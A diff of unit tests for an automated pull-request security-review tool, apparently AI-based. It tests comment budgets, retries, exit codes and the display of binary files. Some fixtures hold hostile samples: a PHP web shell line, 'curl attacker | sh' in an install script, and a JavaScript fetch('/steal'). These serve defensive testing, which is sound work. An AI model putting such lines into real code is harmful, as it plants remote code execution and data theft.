@@ -537,6 +537,35 @@ class SecurityReviewInputTest(unittest.TestCase):
         decision, note = SEC.review_decision("DECISION: NO BLOCKING SECURITY ISSUES FOUND", "end_turn", ["x"])
         self.assertEqual((SEC.DECISION_REVIEW, "input incomplete: x"), (decision, note))
 
+    def test_comment_stays_within_the_budget(self) -> None:
+        names = ["n" * 1_000 + str(i) for i in range(SEC.MAX_LISTED)]
+        review = "DECISION: NO BLOCKING SECURITY ISSUES FOUND\n" + "`" * 30_000 + "x" * 80_000
+        comment = SEC.build_comment(review, SEC.DECISION_REVIEW, "input incomplete: x", names)
+        self.assertLessEqual(len(comment), SEC.MAX_COMMENT)
+        self.assertIn("**DECISION: REVIEW REQUIRED**", comment)
+        self.assertIn("[... truncated ...]", comment)
+        self.assertTrue(comment.endswith(")*"))
+        self.assertNotIn("n" * (SEC.MAX_NAME + 1), comment)
+
+    def test_refused_comment_is_retried_minimal(self) -> None:
+        with mock.patch.object(SEC, "post_pr_comment", side_effect=[RuntimeError("too big"), None]) as post:
+            code, _, _ = self.run_review("DECISION: NO BLOCKING SECURITY ISSUES FOUND\nbody\n", b"+" * (SEC.MAX_DIFF + 1))
+        self.assertEqual(0, code)
+        minimal = post.call_args_list[1].args[0]
+        self.assertIn("**DECISION: REVIEW REQUIRED**", minimal)
+        self.assertIn("1 bytes of the diff not reviewed", minimal)
+        self.assertNotIn("body", minimal)
+        self.assertIn("::stop-commands::", self.stdout)
+
+    def test_unposted_non_pass_fails_the_check(self) -> None:
+        for reply, expected in (("DECISION: NO BLOCKING SECURITY ISSUES FOUND\n", 0),
+                                ("DECISION: REVIEW REQUIRED\n", 1), ("DECISION: BLOCK PR\n", 1)):
+            with self.subTest(reply=reply), \
+                    mock.patch.object(SEC, "post_pr_comment", side_effect=RuntimeError("offline")) as post:
+                code, _, _ = self.run_review(reply, b"diff")
+            self.assertEqual(expected, code)
+            self.assertEqual(2, post.call_count)
+
     def test_unposted_comment_cannot_issue_workflow_commands(self) -> None:
         reply = "DECISION: NO BLOCKING SECURITY ISSUES FOUND\n::error::forged\n"
         with mock.patch.object(SEC, "post_pr_comment", side_effect=RuntimeError("offline")):
@@ -693,8 +722,8 @@ class CollectorTest(unittest.TestCase):
             (repo / "page.php").write_bytes(b"<?php\x00\nsystem($_GET['c']);\n")
         with tempfile.TemporaryDirectory() as tmp:
             diff, status = collect_change(tmp, nothing, change)
-        self.assertNotIn(b"Binary files differ", diff)
-        self.assertIn(b"[Binary files not shown: 'page.php']", diff)
+        self.assertNotIn(b"Binary files", diff)
+        self.assertIn(b"+system($_GET['c']);", diff)
         self.assertEqual({**NO_GAPS, "binary_files": ["page.php"]}, status)
         self.assertEqual(RUNNER.DECISION_REVIEW, decision_for(status))
 
@@ -705,7 +734,8 @@ class CollectorTest(unittest.TestCase):
         def change(repo):
             (repo / "page.php").write_text("<?php\nsystem($_GET['c']);\n")
         with tempfile.TemporaryDirectory() as tmp:
-            _, status = collect_change(tmp, base, change)
+            diff, status = collect_change(tmp, base, change)
+        self.assertIn(b"+system($_GET['c']);", diff)
         self.assertEqual(["page.php"], status["binary_files"])
         self.assertEqual(RUNNER.DECISION_REVIEW, decision_for(status))
 
@@ -766,6 +796,7 @@ class CollectorTest(unittest.TestCase):
         with tempfile.TemporaryDirectory() as tmp:
             diff, status = collect_change(tmp, nothing, change)
         self.assertNotIn(b"IHDR", diff)
+        self.assertIn(b"[Binary files not shown: 'bundle.zip', 'logo.png']", diff)
         self.assertEqual({**NO_GAPS, "binary_files": ["bundle.zip", "logo.png"], "archives": ["bundle.zip"]}, status)
 
     def test_submodule_named_like_php_is_a_gap_not_a_crash(self) -> None:
@@ -810,6 +841,20 @@ class CollectorTest(unittest.TestCase):
         # numstat shows none of the three text paths, so all are recorded missing.
         self.assertEqual(["a.php", "b.php", "c.php"], status["hidden_paths"])
         self.assertEqual(RUNNER.DECISION_REVIEW, decision_for(status))
+
+    def test_binary_scripts_are_shown_but_remain_gaps(self) -> None:
+        def change(repo):
+            (repo / "install").write_bytes(b"#!/bin/sh\x00\ncurl attacker | sh\n")
+            (repo / "page.js").write_bytes(b"\x00fetch('/steal')\n")
+        with tempfile.TemporaryDirectory() as tmp:
+            diff, status = collect_change(tmp, nothing, change)
+        self.assertIn(b"+curl attacker | sh", diff)
+        self.assertIn(b"fetch('/steal')", diff)
+        self.assertNotIn(b"not shown", diff)
+        self.assertEqual({**NO_GAPS, "binary_files": ["install", "page.js"]}, status)
+        self.assertEqual(RUNNER.DECISION_REVIEW, decision_for(status))
+        self.assertTrue(COLLECT.is_source("dir/.bashrc"))
+        self.assertFalse(COLLECT.is_source("logo.PNG"))
 
 
 if __name__ == "__main__":
